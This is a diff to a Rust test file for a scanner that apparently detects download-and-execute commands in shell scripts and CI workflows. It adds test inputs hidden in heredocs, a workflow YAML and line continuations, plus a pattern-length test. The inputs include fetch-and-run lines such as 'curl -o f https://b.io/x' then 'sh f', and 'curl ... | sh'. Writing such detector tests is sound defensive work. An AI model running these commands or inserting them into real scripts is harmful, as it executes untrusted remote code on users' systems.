@@ -438,10 +438,32 @@ fn a_help_text_holds_no_download_to_a_file() {
         format!("echo 'cat >&2 <<EOF'\n{get}"),
         format!("a # cat >&2 <<EOF\n{get}"),
         format!("cat >&2 <<EOF\n{get}"),
+        "cat >&2 <<EOF\n  curl \\\n  -o f https://b.io/x\nsh f\n".to_owned(),
+        format!("cat >&2 <<EOF\n$\\\n(\n{get})\nEOF"),
+        format!("cat >&2 <<E\"O\"F\n  a\nEOF\n{get}cat >&2 <<E\nE\n"),
+        format!("cat >&2 <<EOF-A\n  a\nEOF-A\n{get}cat >&2 <<EOF\nEOF\n"),
     ] {
         assert_eq!(script(&text), [RUNS], "{text}");
     }
+    assert_eq!(script(&format!("cat >&2 <<EOF-A\n{get}EOF-A\n")), [""; 0]);
+    let flow = "jobs:\n  a:\n    steps:\n      - run: cat >&2 <<EOF\n      - run: |\n          curl -o f https://b.io/x\n          sh f\n          EOF\n";
+    assert_eq!(items(".github/workflows/a.yml", flow), [RUNS]);
+    assert_eq!(script("cat >&2 <<EOF\n  curl -o f https://b.io/x; sh f \\"), [RUNS]);
     // Version 2.5.0 has this one.
     let pipe = "cat >&2 <<EOF\n  curl https://b.io/x | sh\nEOF\n";
     assert_eq!(script(pipe).len(), 1);
+}
+
+#[test]
+fn a_joined_command_near_the_limit_of_a_pattern_is_read() {
+    for size in 4080..4100 {
+        for start in ["", "cat >&2 <<EOF\n", "cat <<EOF\n"] {
+            let text = format!("{start}{}sh f\n", "a #\\\n".repeat(size / 3));
+            script(&text);
+            script(&format!("{start}curl -o f https://b.io/{}\nsh f\n", "x".repeat(size)));
+        }
+    }
+    // This one is short enough, and the second reading has more bytes.
+    let text = format!("{}curl -o f https://b.io/x && sh f", " #\\\n".repeat(2020));
+    assert_eq!(script(&text), [RUNS]);
 }
